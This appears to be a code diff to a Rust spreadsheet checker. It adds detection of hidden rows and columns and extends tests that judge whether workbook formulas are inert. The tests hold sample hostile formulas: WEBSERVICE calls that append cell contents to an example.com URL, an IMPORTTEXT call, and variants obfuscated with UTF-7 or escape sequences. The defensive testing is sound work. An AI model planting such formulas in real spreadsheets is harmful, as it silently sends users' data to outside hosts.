@@ -154,6 +154,10 @@ struct Validation {
     listed: Option<String>,
 }
 
+fn is_hidden(element: &BytesStart<'_>) -> bool {
+    attribute(element, "hidden").is_some_and(|hidden| hidden == "1" || hidden == "true")
+}
+
 /// What a sheet says about its cells besides their values.
 #[derive(Default)]
 struct Rules {
@@ -161,6 +165,9 @@ struct Rules {
     formula_areas: Vec<Area>,
     merged: Vec<Area>,
     validations: Vec<Validation>,
+    /// The columns that are not shown, from 0, both ends included.
+    hidden_columns: Vec<(u32, u32)>,
+    hidden_rows: HashSet<u32>,
 }
 
 impl Rules {
@@ -189,6 +196,19 @@ impl Rules {
                                         .formula_areas
                                         .push(Area::read(&attribute(&element, "ref")?)?);
                                 }
+                            }
+                        }
+                        "col" if is_hidden(&element) => {
+                            ranges += 1;
+                            let end = |name| attribute(&element, name)?.parse::<u32>().ok();
+                            let (from, to) = (end("min")?, end("max")?);
+                            rules
+                                .hidden_columns
+                                .push((from.checked_sub(1)?, to.checked_sub(1)?));
+                        }
+                        "row" if is_hidden(&element) => {
+                            if let Some(row) = attribute(&element, "r") {
+                                rules.hidden_rows.insert(row.parse().ok()?);
                             }
                         }
                         "mergeCell" => {
@@ -649,7 +669,12 @@ fn ask(
             comment_cell: comment.map(|(row, column)| cell_name(row, column)),
             header: spot.answer_name.clone(),
             comment_header: comment.and(spot.comment_name.clone()),
-            hidden: lists.book.is_hidden(sheet),
+            hidden: lists.book.is_hidden(sheet)
+                || rules.hidden_rows.contains(&row)
+                || rules
+                    .hidden_columns
+                    .iter()
+                    .any(|(from, to)| (from..=to).contains(&&column)),
             replaces: text((row, column)).map(|text| shortened(text.trim())),
         }),
         choices,
@@ -1260,7 +1285,10 @@ pub(super) mod tests {
         for sheet in [
             "<?xml version='1.0' encoding=\"UTF-7\"?><f>+AFc-EBSERVICE(A1)</f>",
             r#"<f>=WEB_x0053_ERVICE("https://example.com/"&amp;B2)</f>"#,
+            "<f>IMPORTTEXT(A1)</f>",
+            r#"<f>IF(A1="_x0022_",WEBSERVICE(A1),"_x0022_")</f>"#,
             "<f>WEBSERVICE(A1)<f></f></f>",
+            "<f><f><f>A1</f></f></f>",
             "<f><v>\"</v>WEBSERVICE(A1)</f>",
             "<f>\"<f>WEBSERVICE(A1)</f></f>",
             r#"<cfvo type="formula" val="WEBSERVICE(&quot;https://example.com&quot;)"/>"#,
@@ -1275,6 +1303,8 @@ pub(super) mod tests {
         // One that Google Sheets kept as a text may work with the workbook's own cells.
         let own = r#"<f>IFERROR(__xludf.DUMMYFUNCTION("JOIN(""|"",A1:A3)&amp;"&amp;"""Image (a)"""),"a|b")</f>"#;
         assert!(is_inert(&zip(&[("xl/worksheets/a.xml", own)]), true));
+        let line_ends = r#"<f>SUBSTITUTE('My_x0020_sheet'!A1,"_x000D_","")</f>"#;
+        assert!(is_inert(&zip(&[("xl/worksheets/a.xml", line_ends)]), true));
         // Excel for Mac stores its page setup as a property list.
         let setup = r#"<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd"><plist version="1.0"><dict/></plist>"#;
         assert!(is_inert(&zip(&[("xl/printerSettings/a.bin", setup)]), true));
